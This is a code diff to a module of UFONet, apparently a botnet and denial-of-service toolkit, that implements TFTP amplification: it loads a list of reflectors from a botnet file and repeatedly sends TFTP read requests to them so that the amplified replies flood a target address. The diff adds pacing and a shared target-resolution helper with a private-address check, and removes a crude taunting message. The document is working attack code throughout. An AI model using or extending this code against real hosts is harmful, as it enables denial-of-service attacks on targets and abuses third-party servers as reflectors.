@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core.mods._attack_common import AttackConfig, AttackError, resolve_target_ip
 from core._target import target_host_port
 import sys, random, socket
 from urllib.parse import urlparse
@@ -24,7 +25,8 @@ except ImportError:
 tftp_file = "botnet/tftp.txt"
 
 # UFONet TFTP Amplification (CARGO) - amp factor ~60x (RFC 1350, RRQ for known file)
-def cargoize(ip, rounds):
+def cargoize(ip, rounds, cfg=None):
+    cfg = cfg if cfg is not None else AttackConfig()
     n=0
     try:
         from core._botnet import load_botnet_file, warn_placeholders
@@ -37,6 +39,7 @@ def cargoize(ip, rounds):
             return
         payload = b'\x00\x01' + b'startup-config\x00' + b'netascii\x00'
         for x in range(int(rounds)):
+            cfg.pace()
             n += 1
             print("[Info] [AI] [CARGO] Hauling 'crate' ["+str(n)+"] across the dock! -> [SLOWING!]")
             for r in reflectors:
@@ -51,23 +54,13 @@ def cargoize(ip, rounds):
         print("[Error] [AI] [CARGO] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class TFTP(object):
-    def attacking(self, target, rounds):
+    def attacking(self, target, rounds, config=None):
+        cfg = config if config is not None else AttackConfig()
         print("[Info] [AI] TFTP Amplification (CARGO) is ready to fire: [", rounds, "crates ]")
         target = target_host_port(target)[0]
         try:
-            ip = socket.gethostbyname(target)
-        except Exception:
-            try:
-                import dns.resolver
-                r = dns.resolver.Resolver()
-                from core._dns_pool import random_resolvers; r.nameservers = random_resolvers(2)
-                url = urlparse(target)
-                a = r.resolve(url.netloc, "A")
-                for rd in a:
-                    ip = str(rd)
-            except Exception:
-                ip = target
-        if ip == "127.0.0.1" or ip == "localhost":
-            print("[Info] [AI] [CARGO] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
+            ip = resolve_target_ip(target, allow_private=cfg.allow_private)
+        except AttackError as _gate:
+            print("[Error] [AI] [CARGO] " + str(_gate))
             return
-        cargoize(ip, rounds)
+        cargoize(ip, rounds, cfg)
